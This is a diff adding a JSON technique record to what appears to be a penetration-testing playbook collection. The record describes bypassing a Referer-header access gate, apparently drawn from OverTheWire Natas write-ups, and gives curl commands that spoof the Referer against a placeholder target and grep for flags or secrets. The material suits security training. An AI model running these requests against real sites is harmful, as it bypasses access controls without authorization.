@@ -1,0 +1,385 @@
+{
+  "schema_version": "2.0",
+  "record_scope": "technique",
+  "search_visibility": "technique",
+  "aliases": [
+    "referer check bypass",
+    "http referer gate"
+  ],
+  "related_techniques": [
+    "idor",
+    "csrf"
+  ],
+  "required_evidence": [
+    {
+      "kind": "artifact",
+      "description": "Denied request without the Referer header",
+      "required": true,
+      "source": ""
+    },
+    {
+      "kind": "artifact",
+      "description": "Successful response with the spoofed Referer",
+      "required": true,
+      "source": ""
+    }
+  ],
+  "prerequisite_checks": [],
+  "tool_details": [],
+  "expected_results": {
+    "success_criteria": [
+      "Direct request denied",
+      "Spoofed Referer accepted",
+      "Protected content or flag returned"
+    ],
+    "artifacts": [
+      "baseline response",
+      "spoofed response"
+    ],
+    "confidence": "high"
+  },
+  "failure_modes": [
+    {
+      "symptom": "Still denied with Referer",
+      "likely_cause": "Server also requires a session or checks Origin",
+      "alternative": "Replay with the session cookie and add Origin",
+      "next_technique": "idor"
+    }
+  ],
+  "difficulty_rationale": "",
+  "estimated_time": {
+    "min_minutes": 5,
+    "max_minutes": 20,
+    "notes": "Usually minutes once the expected origin is identified."
+  },
+  "secrets_policy": {
+    "scope": "technique",
+    "contains_live_secrets": false,
+    "redaction": "flags,credentials,tokens,private_keys",
+    "challenge_context_ref": ""
+  },
+  "challenge_context": {},
+  "quality_flags": [],
+  "id": "gap-http-referer-access-bypass",
+  "technique_id": "TECH-58F565F4E74B9E4E",
+  "name": "Referer header access-control bypass",
+  "category": "web",
+  "schema_category": "",
+  "subcategory": "access_control",
+  "platform": "Web apps gating pages on the Referer header",
+  "difficulty": "easy",
+  "os": "",
+  "services": [
+    "http"
+  ],
+  "technologies": [
+    "HTTP",
+    "Referer",
+    "PHP",
+    "Flask"
+  ],
+  "description": "Some applications allow a protected page only when the browser arrives from an expected page, checking the Referer header. The header is fully client-controlled, so replaying the request with a matching Referer reaches the protected content.",
+  "concept": "Referer is an untrusted request header; a navigation-based gate is not authorization.",
+  "objective": "Reach a page that is gated on the Referer header without navigating through the expected page.",
+  "prerequisites": [],
+  "indicators": [
+    "Direct request returns 403 or redirects, but the page works when linked from another page",
+    "JavaScript or server checks HTTP_REFERER",
+    "Protected page is linked from a public page",
+    "No session or role check on the endpoint"
+  ],
+  "flag_method": {
+    "method": "Read the protected page returned after spoofing the Referer.",
+    "location": "Protected endpoint response.",
+    "format": "PREFIX{placeholder}"
+  },
+  "lessons_learned": [
+    "Referer is a client header, never an authorization control.",
+    "Trailing slash, scheme, and full path variations matter.",
+    "POST checks often use Origin instead of Referer."
+  ],
+  "negative_results": [],
+  "source": {
+    "repository": "Xempt404/overthewire-writeup-summaries",
+    "author": "Xempt404",
+    "license": "not stated",
+    "retrieved_at": "2026-12-02"
+  },
+  "source_urls": [],
+  "source_repository": "Xempt404/overthewire-writeup-summaries",
+  "author": "Xempt404",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Derived from OverTheWire Natas level summaries; not independently executed.",
+    "evidence": "Corpus notes from Xempt404/overthewire-writeup-summaries.",
+    "method": "",
+    "independent": false,
+    "reproduced_at": "",
+    "evidence_level": "",
+    "reviewer": "",
+    "updated_at": "2026-12-02T11:56:55.000916+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Derived from OverTheWire Natas level summaries; not independently executed. Corpus notes from Xempt404/overthewire-writeup-summaries.",
+  "when": {
+    "signals": [
+      "403 on direct request",
+      "referer check",
+      "navigation-gated page"
+    ],
+    "services": [
+      "http",
+      "https"
+    ],
+    "os": "",
+    "not_for": []
+  },
+  "steps": [
+    {
+      "id": "baseline",
+      "order": 1,
+      "phase": "analysis",
+      "title": "Confirm the direct request is blocked",
+      "action": "Request the protected page without a Referer and record the denial.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -s -i 'http://{target}/protected' | head -20",
+      "commands": [
+        {
+          "shell": "curl -s -i 'http://{target}/protected' | head -20",
+          "description": "",
+          "expected": "403, redirect, or an error page."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "403, redirect, or an error page.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Try with and without the session cookie to isolate the check.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "expected",
+      "order": 2,
+      "phase": "analysis",
+      "title": "Find the expected origin",
+      "action": "Inspect links, JavaScript, and redirects for the page the check expects.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -s 'http://{target}/' | grep -oE 'href=\"[^\"]+\"|https?://[^\" ]+' | sort -u | head -30",
+      "commands": [
+        {
+          "shell": "curl -s 'http://{target}/' | grep -oE 'href=\"[^\"]+\"|https?://[^\" ]+' | sort -u | head -30",
+          "description": "",
+          "expected": "A public page such as /index or /home that links to the protected page."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "A public page such as /index or /home that links to the protected page.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Try the site root, the login page, and the same host with and without a trailing slash.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "spoof",
+      "order": 3,
+      "phase": "exploitation",
+      "title": "Replay with a matching Referer",
+      "action": "Add the expected Referer header and request the protected page again.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -s -i -H 'Referer: http://{target}/' 'http://{target}/protected' | head -40",
+      "commands": [
+        {
+          "shell": "curl -s -i -H 'Referer: http://{target}/' 'http://{target}/protected' | head -40",
+          "description": "",
+          "expected": "Protected content or the flag instead of the denial."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Protected content or the flag instead of the denial.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Try https, a trailing slash, a full path, or add an Origin header for POST requests.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "confirm",
+      "order": 4,
+      "phase": "verification",
+      "title": "Confirm access and extract the secret",
+      "action": "Verify the response is the real protected page and read the flag.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -s -H 'Referer: http://{target}/' 'http://{target}/protected' | grep -iE 'flag|secret|admin'",
+      "commands": [
+        {
+          "shell": "curl -s -H 'Referer: http://{target}/' 'http://{target}/protected' | grep -iE 'flag|secret|admin'",
+          "description": "",
+          "expected": "The protected content is returned."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "The protected content is returned.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Check whether the app also trusts X-Forwarded-Host or X-Original-URL.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "baseline",
+      "order": 1,
+      "phase": "analysis",
+      "title": "Confirm the direct request is blocked",
+      "action": "Request the protected page without a Referer and record the denial.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -s -i 'http://{target}/protected' | head -20",
+      "commands": [
+        {
+          "shell": "curl -s -i 'http://{target}/protected' | head -20",
+          "description": "",
+          "expected": "403, redirect, or an error page."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "403, redirect, or an error page.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Try with and without the session cookie to isolate the check.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "expected",
+      "order": 2,
+      "phase": "analysis",
+      "title": "Find the expected origin",
+      "action": "Inspect links, JavaScript, and redirects for the page the check expects.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -s 'http://{target}/' | grep -oE 'href=\"[^\"]+\"|https?://[^\" ]+' | sort -u | head -30",
+      "commands": [
+        {
+          "shell": "curl -s 'http://{target}/' | grep -oE 'href=\"[^\"]+\"|https?://[^\" ]+' | sort -u | head -30",
+          "description": "",
+          "expected": "A public page such as /index or /home that links to the protected page."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "A public page such as /index or /home that links to the protected page.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Try the site root, the login page, and the same host with and without a trailing slash.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "spoof",
+      "order": 3,
+      "phase": "exploitation",
+      "title": "Replay with a matching Referer",
+      "action": "Add the expected Referer header and request the protected page again.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -s -i -H 'Referer: http://{target}/' 'http://{target}/protected' | head -40",
+      "commands": [
+        {
+          "shell": "curl -s -i -H 'Referer: http://{target}/' 'http://{target}/protected' | head -40",
+          "description": "",
+          "expected": "Protected content or the flag instead of the denial."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Protected content or the flag instead of the denial.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Try https, a trailing slash, a full path, or add an Origin header for POST requests.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "confirm",
+      "order": 4,
+      "phase": "verification",
+      "title": "Confirm access and extract the secret",
+      "action": "Verify the response is the real protected page and read the flag.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -s -H 'Referer: http://{target}/' 'http://{target}/protected' | grep -iE 'flag|secret|admin'",
+      "commands": [
+        {
+          "shell": "curl -s -H 'Referer: http://{target}/' 'http://{target}/protected' | grep -iE 'flag|secret|admin'",
+          "description": "",
+          "expected": "The protected content is returned."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "The protected content is returned.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Check whether the app also trusts X-Forwarded-Host or X-Original-URL.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "curl",
+    "Burp Suite"
+  ],
+  "playbook_type": "technique",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-12-02T11:56:55.001103+00:00",
+  "updated_at": "2026-12-02T11:56:55.001108+00:00"
+}
